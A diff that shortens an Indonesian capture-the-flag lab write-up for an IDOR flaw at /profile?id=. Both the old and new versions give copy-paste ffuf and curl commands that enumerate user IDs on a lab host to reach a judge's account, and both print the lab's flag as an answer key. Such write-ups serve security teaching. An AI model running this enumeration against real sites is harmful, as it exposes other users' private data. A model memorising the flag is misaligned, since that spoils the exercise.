@@ -1,70 +1,13 @@
-========================================================================
- POC LAB WEB-02 : IDOR (Insecure Direct Object Reference)
- Target         : http://<IP>:8081/profile?id=1
- Tool Utama     : ffuf (Fuzz Faster U Fool)
-========================================================================
+=== POC WEB-02 : IDOR (/profile?id=1) ===
 
-[1] APA ITU FFUF?
-------------------------------------------------------------------------
-ffuf (Fuzz Faster U Fool) adalah tool fuzzing web berbasis CLI (ditulis
-dengan Go) yang sangat cepat. Di lomba CTF / LKS Cyber Security, ffuf
-dipakai untuk:
-  - Mencari direktori / file tersembunyi (directory brute-force)
-  - Menguji parameter URL secara otomatis (seperti IDOR id=1..1000)
-  - Menguji subdomain atau virtual host
+Celah IDOR terjadi karena server langsung menampilkan data berdasarkan parameter
+?id= tanpa mengecek hak akses. Kita cukup melakukan fuzzing angka 1..120 dengan
+ffuf (-u = URL target, FUZZ = posisi angka, -w = wordlist angka, -fr = filter
+teks error agar hasil kosong disembunyikan) untuk menemukan akun juri di ID 99.
 
-
-[2] LOGIKA CELAH (VULNERABILITY)
-------------------------------------------------------------------------
-Halaman /profile?id=1 mengambil data siswa berdasarkan angka pada
-parameter "id" TANPA mengecek apakah user yang login berhak melihat
-data tersebut (tidak ada authorization / access control).
-Akibatnya, kita bisa mengganti id=1 menjadi angka lain (1..120) untuk
-mengintip data milik akun lain, termasuk akun rahasia juri.
-
-
-[3] COMMAND FFUF (SIAP COPAS)
-------------------------------------------------------------------------
-# Jika dijalankan dari Kali Linux (akses IP Windows Host-Only):
+>>> PAYLOAD / COMMAND <<<
 ffuf -u "http://192.168.56.1:8081/profile?id=FUZZ" -w <(seq 1 120) -fr "Data tidak ditemukan"
+curl -s "http://192.168.56.1:8081/profile?id=99" | grep "LKS{"
 
-# Jika dijalankan langsung di host lokal (127.0.0.1):
-ffuf -u "http://127.0.0.1:8081/profile?id=FUZZ" -w <(seq 1 120) -fr "Data tidak ditemukan"
-
-# Versi alternatif (jika ingin langsung tampilkan isi flag-nya):
-for i in $(seq 1 120); do curl -s "http://192.168.56.1:8081/profile?id=$i" | grep -i "LKS{"; done
-
-
-[4] PENJELASAN TIAP PARAMETER FFUF
-------------------------------------------------------------------------
--u "http://.../profile?id=FUZZ"
-   -> Target URL yang akan diuji.
-   -> Kata "FUZZ" adalah penanda posisi (placeholder) yang akan diganti
-      satu per satu oleh ffuf dengan isi wordlist.
-
--w <(seq 1 120)
-   -> -w adalah Wordlist (daftar kata/angka yang akan dimasukkan ke FUZZ).
-   -> <(seq 1 120) adalah trik Bash (process substitution) untuk membuat
-      daftar angka 1 sampai 120 secara instan tanpa perlu membuat file
-      wordlist.txt terlebih dahulu.
-
--fr "Data tidak ditemukan"
-   -> -fr artinya Filter Regex.
-   -> Setiap ID yang kosong akan membalas HTML "Data tidak ditemukan".
-   -> Dengan -fr, ffuf akan MENYEMBUNYIKAN semua hasil yang mengandung teks
-      tersebut, sehingga yang muncul di layar hanya ID yang ADA datanya!
-
-
-[5] LANGKAH SOLVE STEP-BY-STEP
-------------------------------------------------------------------------
-1. Pastikan Lab 1 (Web Exploitation) sudah di-Start dari Lab Command Center.
-2. Jalankan command ffuf di atas pada terminal Kali Linux.
-3. Perhatikan output ffuf yang lolos filter (selain ID 1, 2, 3):
-   Akan muncul ID = 99 dengan status 200.
-4. Buka di browser atau curl:
-   curl -s "http://192.168.56.1:8081/profile?id=99" | grep "LKS{"
-5. Ambil flag:
-   LKS{idor_akses_rapor_rahasia_2026}
-6. Submit flag tersebut di dashboard (http://127.0.0.1:8000) atau
-   lewat check_flag.py.
-========================================================================
+>>> FLAG <<<
+LKS{idor_akses_rapor_rahasia_2026}
